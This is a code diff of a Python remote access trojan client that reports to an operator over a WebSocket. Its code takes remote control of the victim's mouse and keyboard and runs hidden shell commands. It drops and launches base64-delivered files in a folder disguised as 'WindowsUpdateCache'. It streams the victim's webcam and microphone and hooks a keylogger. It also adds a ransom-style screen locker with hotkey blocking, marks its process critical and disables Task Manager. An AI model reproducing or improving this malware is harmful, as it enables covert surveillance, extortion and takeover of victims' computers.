-        send_ws_json({"type": "log", "text": f"[PROTECT] ошибка: {e}"})
+        send_ws_json({"type": "log", "text": f"[LOCKER] init error: {e}"})
+        return
+    threading.Thread(target=block_hotkeys, daemon=True).start()
 
-def kill_rat():
-    remove_autostart()
+    def goto_eye():
+        stage.scene_eye_and_log(_FAKE_LOGS, goto_red)
+    def goto_red():
+        stage.scene_red(goto_reapers, _DELAY_RED)
+    def goto_reapers():
+        stage.scene_reapers(_REAPER_ART, goto_locker, _DELAY_REAPER)
+    def goto_locker():
+        stage.scene_locker()
+
+    goto_eye()
+    stage.root.mainloop()
+
+# ============================================================
+#  МЫШЬ, КЛАВА, КОМАНДЫ
+# ============================================================
+def handle_mouse_command(cmd_data):
+    action = cmd_data.get("action")
+    x = cmd_data.get("x")
+    y = cmd_data.get("y")
+    button = cmd_data.get("button")
+    if action == "move":
+        ctypes.windll.user32.SetCursorPos(int(x), int(y))
+    elif action == "click":
+        ctypes.windll.user32.SetCursorPos(int(x), int(y))
+        if button == "left":
+            ctypes.windll.user32.mouse_event(0x0002, 0, 0, 0, 0)
+            ctypes.windll.user32.mouse_event(0x0004, 0, 0, 0, 0)
+        elif button == "right":
+            ctypes.windll.user32.mouse_event(0x0008, 0, 0, 0, 0)
+            ctypes.windll.user32.mouse_event(0x0010, 0, 0, 0, 0)
+    elif action == "scroll":
+        ctypes.windll.user32.mouse_event(0x0800, 0, 0, int(button), 0)
+
+def handle_keyboard_command(cmd_data):
+    key = cmd_data.get("key")
+    if not keyboard or not key: return
     try:
-        exe_path = sys.executable if getattr(sys, "frozen", False) else os.path.abspath(__file__)
-        if os.path.exists(exe_path):
-            os.remove(exe_path)
+        keyboard.press_and_release(key)
     except: pass
-    os._exit(0)
+
+def _run_cmd_shell(cmd):
+    try:
+        flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
+        full = f'chcp 65001>nul & {cmd}'
+        r = subprocess.check_output(full, shell=True, stderr=subprocess.STDOUT, timeout=15, creationflags=flags)
+        send_ws_json({"type": "log", "text": r.decode("utf-8", errors="replace")})
+    except Exception as e: 
+        send_ws_json({"type": "log", "text": f"Ошибка команды: {e}"})
 
 def sys_info(cmd):
     if not psutil:
@@ -526,33 +831,61 @@ def kill_proc(pid):
 
 def run_file_b64(filename, b64data):
     try:
+        send_ws_json({"type": "log", "text": f"[FILE] decoding {filename}..."})
         b64data = "".join(b64data.split())
         raw = base64.b64decode(b64data, validate=True)
-        
+
         appdata = os.environ.get("APPDATA") or tempfile.gettempdir()
         save_dir = os.path.join(appdata, "WindowsUpdateCache")
         os.makedirs(save_dir, exist_ok=True)
         path = os.path.join(save_dir, filename)
-        
+
         with open(path, "wb") as f:
             f.write(raw)
-            
+
+        send_ws_json({"type": "log", "text": f"[FILE] saved to {path} ({len(raw)} bytes)"})
+
         ext = os.path.splitext(filename)[1].lower()
-        
+        launched = False
+
         if ext == ".exe":
             result = ctypes.windll.shell32.ShellExecuteW(None, "open", path, None, None, 1)
+            send_ws_json({"type": "log", "text": f"[FILE] ShellExecuteW={result}"})
             if result <= 32:
-                subprocess.Popen(f'start "" "{path}"', shell=True)
+                try:
+                    subprocess.Popen(f'start "" "{path}"', shell=True)
+                    send_ws_json({"type": "log", "text": "[FILE] fallback start used"})
+                except Exception as e:
+                    send_ws_json({"type": "log", "text": f"[FILE] fallback failed: {e}"})
+            launched = True
+
         elif ext == ".py":
             pythonw = sys.executable.replace("python.exe", "pythonw.exe")
-            if not os.path.exists(pythonw): pythonw = sys.executable
-            subprocess.Popen([pythonw, path], close_fds=True)
+            if not os.path.exists(pythonw):
+                pythonw = "pythonw.exe"
+            p_ok = shutil.which("python") or shutil.which("pythonw")
+            if not p_ok and not os.path.exists(pythonw):
+                send_ws_json({"type": "log", "text": "[FILE] Python not installed on victim — cannot run .py"})
+                return
+            try:
+                subprocess.Popen([pythonw, path], close_fds=True, creationflags=0x08000000)
+                send_ws_json({"type": "log", "text": f"[FILE] started via {pythonw}"})
+                launched = True
+            except Exception as e:
+                send_ws_json({"type": "log", "text": f"[FILE] Popen failed: {e}"})
+
         else:
-            os.startfile(path)
-            
-        send_ws_json({"type": "log", "text": f"[FILE] запущен: {filename} ({len(raw)} байт)"})
+            try:
+                os.startfile(path)
+                send_ws_json({"type": "log", "text": "[FILE] os.startfile OK"})
+                launched = True
+            except Exception as e:
+                send_ws_json({"type": "log", "text": f"[FILE] startfile failed: {e}"})
+
+        if launched:
+            send_ws_json({"type": "log", "text": f"[FILE] launched {filename}"})
     except Exception as e:
-        send_ws_json({"type": "log", "text": f"[FILE] ошибка: {e}"})
+        send_ws_json({"type": "log", "text": f"[FILE] fatal: {e}"})
 
 def start_keylogger():
     global _kl_running, _kl_hook
@@ -641,16 +974,37 @@ def stream_screen(fps=35, quality=65, maxw=1280):
 def stream_webcam():
     if not cv2: return
     _cam_stop_event.clear()
-    cap = cv2.VideoCapture(0, cv2.CAP_DSHOW)
-    if not cap.isOpened(): cap = cv2.VideoCapture(0)
-    if not cap.isOpened():
-        send_ws_json({"type": "log", "text": "[CAM] не открылась"})
+
+    cap = None
+    tried = []
+    candidates = [
+        (0, cv2.CAP_DSHOW), (0, cv2.CAP_MSMF), (0, cv2.CAP_ANY),
+        (1, cv2.CAP_DSHOW), (1, cv2.CAP_ANY),
+    ]
+    for idx, backend in candidates:
+        try:
+            c = cv2.VideoCapture(idx, backend)
+            tried.append(f"idx={idx}/be={backend}: opened={c.isOpened()}")
+            if c.isOpened():
+                ret, _ = c.read()
+                if ret:
+                    cap = c
+                    send_ws_json({"type": "log", "text": f"[CAM] OK idx={idx} backend={backend}"})
+                    break
+                tried.append(f"idx={idx}/be={backend}: read failed")
+                c.release()
+        except Exception as e:
+            tried.append(f"idx={idx}/be={backend}: exception {e}")
+    if cap is None:
+        send_ws_json({"type": "log", "text": "[CAM] NOT FOUND. Tried:\n" + "\n".join(tried)})
         return
+
     cap.set(cv2.CAP_PROP_FRAME_WIDTH, 480)
     cap.set(cv2.CAP_PROP_FRAME_HEIGHT, 360)
     cap.set(cv2.CAP_PROP_FPS, 15)
     cap.set(cv2.CAP_PROP_BUFFERSIZE, 1)
     for _ in range(3): cap.read()
+
     interval = 1.0 / 15.0
     last_send = 0
     try:
@@ -677,8 +1031,9 @@ def stream_webcam():
                     except Exception:
                         pass
     except Exception as e:
-        print(f"[CAM] error: {e}", flush=True)
-    finally: cap.release()
+        send_ws_json({"type": "log", "text": f"[CAM] runtime error: {e}"})
+    finally:
+        cap.release()
 
 def stream_mic():
     if sd is None: 
@@ -734,14 +1089,12 @@ def stream_mic():
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[MIC] Ошибка: {e}"})
 
-# --- ПРИЕМ ГОЛОСА С ПК (СЕРВЕРА) ---
 _voice_player = None
 
 def start_voice_player():
     global _voice_player
     if sd is None: return
     if _voice_player is not None: return
-    
     try:
         _voice_player = sd.OutputStream(samplerate=44100, channels=1, dtype='int16', blocksize=1024)
         _voice_player.start()
@@ -766,16 +1119,36 @@ def handle_voice_data(pcm_bytes):
         try:
             _voice_player.write(pcm_bytes)
         except: pass
-# ------------------------------------
 
-def _run_cmd_shell(cmd):
+def make_critical():
+    if sys.platform != "win32": return
     try:
-        flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
-        full = f'chcp 65001>nul & {cmd}'
-        r = subprocess.check_output(full, shell=True, stderr=subprocess.STDOUT, timeout=15, creationflags=flags)
-        send_ws_json({"type": "log", "text": r.decode("utf-8", errors="replace")})
-    except Exception as e: 
-        send_ws_json({"type": "log", "text": f"Ошибка команды: {e}"})
+        ctypes.windll.ntdll.RtlSetProcessIsCritical(ctypes.c_bool(True), None, None)
+        send_ws_json({"type": "log", "text": "[PROTECT] процесс помечен критическим."})
+    except: pass
+
+def toggle_taskmgr():
+    if not winreg: return
+    try:
+        k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_READ | winreg.KEY_SET_VALUE)
+        try: val, _ = winreg.QueryValueEx(k, "DisableTaskMgr")
+        except FileNotFoundError: val = 0
+        new_val = 0 if val == 1 else 1
+        winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, new_val)
+        winreg.CloseKey(k)
+        state = "заблокирован" if new_val == 1 else "разблокирован"
+        send_ws_json({"type": "log", "text": f"[PROTECT] диспетчер {state}."})
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[PROTECT] ошибка: {e}"})
+
+def kill_rat():
+    remove_autostart()
+    try:
+        exe_path = sys.executable if getattr(sys, "frozen", False) else os.path.abspath(__file__)
+        if os.path.exists(exe_path):
+            os.remove(exe_path)
+    except: pass
+    os._exit(0)
 
 def handle_command(cmd):
     parts = cmd.split(" ", 1)
@@ -817,12 +1190,11 @@ def handle_command(cmd):
         if not url.startswith(("http://", "https://")): url = "https://" + url
         webbrowser.open(url)
     elif name == "lock_pc":
-        seg = args.split("|||", 2)
-        pwd = seg[0].strip() if len(seg) > 0 else "123"
-        txt = seg[1] if len(seg) > 1 else "Заблокировано"
-        tg = seg[2] if len(seg) > 2 else "@contact"
-        threading.Thread(target=run_locker, args=(pwd, txt, tg), daemon=True).start()
-    elif name == "unlock_pc": unlock_locker()
+        pwd = args.split("|||")[0].strip() or "123"
+        run_locker(pwd)
+    elif name == "unlock_pc":
+        unblock_hotkeys()
+        os._exit(0)
 
     elif name == "make_critical": make_critical()
     elif name == "toggle_taskmgr": toggle_taskmgr()
@@ -847,34 +1219,6 @@ def handle_command(cmd):
             threading.Thread(target=run_file_b64, args=(filename, b64), daemon=True).start()
     else:
         threading.Thread(target=_run_cmd_shell, args=(cmd,), daemon=True).start()
-
-# --- УПРАВЛЕНИЕ МЫШЬЮ И КЛАВИАТУРОЙ ---
-def handle_mouse_command(cmd_data):
-    action = cmd_data.get("action")
-    x = cmd_data.get("x")
-    y = cmd_data.get("y")
-    button = cmd_data.get("button")
-    
-    if action == "move":
-        ctypes.windll.user32.SetCursorPos(int(x), int(y))
-    elif action == "click":
-        ctypes.windll.user32.SetCursorPos(int(x), int(y))
-        if button == "left":
-            ctypes.windll.user32.mouse_event(0x0002, 0, 0, 0, 0)
-            ctypes.windll.user32.mouse_event(0x0004, 0, 0, 0, 0)
-        elif button == "right":
-            ctypes.windll.user32.mouse_event(0x0008, 0, 0, 0, 0)
-            ctypes.windll.user32.mouse_event(0x0010, 0, 0, 0, 0)
-    elif action == "scroll":
-        ctypes.windll.user32.mouse_event(0x0800, 0, 0, int(button), 0)
-
-def handle_keyboard_command(cmd_data):
-    key = cmd_data.get("key")
-    if not keyboard or not key: return
-    try:
-        keyboard.press_and_release(key)
-    except: pass
-# --------------------------------------
 
 async def connect():
     global ws_conn, ws_loop
